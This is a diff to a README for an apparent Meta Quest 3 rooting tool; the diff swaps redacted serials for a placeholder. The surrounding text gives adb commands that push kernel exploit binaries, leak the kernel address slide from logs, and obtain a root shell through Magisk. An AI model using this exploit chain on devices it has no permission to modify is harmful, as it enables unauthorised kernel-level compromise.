@@ -4,7 +4,7 @@
 
 | | |
 |---|---|
-| Device | Meta Quest 3, serial `REDACTED` |
+| Device | Meta Quest 3 |
 | Kernel | `5.10.252-g3da587732ff5` (aarch64, Qualcomm g3da5) |
 | Boot (ID proof) | `9f6185b4-f943-4211-9d9d-475129fdda8b` |
 | Boot (caps + Magisk) | `c6c14247-6b03-4cce-b6ed-71f1b764a0d1` |
@@ -44,7 +44,7 @@ debugging enabled. It:
 - waits for the runtime Magisk payload and verifies `su -c id` really reports
   `uid=0`, then prints the proof.
 
-Pass a serial as the first argument if needed (`ROOT.bat REDACTED`) or use
+Pass a serial as the first argument if needed (`ROOT.bat YOUR_SERIAL`) or use
 `-Attempts N` to change the retry budget. The script stops on an already-rooted
 boot and never reboots the headset by itself. The orchestration lives in
 `src/bingsu_oneclick.ps1`; the retry loops stay on-device in `bingsu_gate.sh` and
@@ -534,15 +534,15 @@ freshly leaked slide and the static table above.
 ### 7.0 Push
 
 ```bash
-adb -s REDACTED push uar_exp_m16 bingsu_hold credhold filterprobe2 /data/local/tmp/
-adb -s REDACTED shell 'chmod 755 /data/local/tmp/uar_exp_m16 /data/local/tmp/bingsu_hold /data/local/tmp/credhold /data/local/tmp/filterprobe2'
+adb -s YOUR_SERIAL push uar_exp_m16 bingsu_hold credhold filterprobe2 /data/local/tmp/
+adb -s YOUR_SERIAL shell 'chmod 755 /data/local/tmp/uar_exp_m16 /data/local/tmp/bingsu_hold /data/local/tmp/credhold /data/local/tmp/filterprobe2'
 ```
 
 ### 7.1 Leak the slide
 
 ```bash
-adb -s REDACTED shell 'cd /data/local/tmp; ./filterprobe2'
-adb -s REDACTED shell "logcat -b kernel -d | grep -o 'x28: [0-9a-f]*' | sort | uniq -c"
+adb -s YOUR_SERIAL shell 'cd /data/local/tmp; ./filterprobe2'
+adb -s YOUR_SERIAL shell "logcat -b kernel -d | grep -o 'x28: [0-9a-f]*' | sort | uniq -c"
 ```
 
 Take the `0xffff…` value, ignore small values from unrelated warnings:
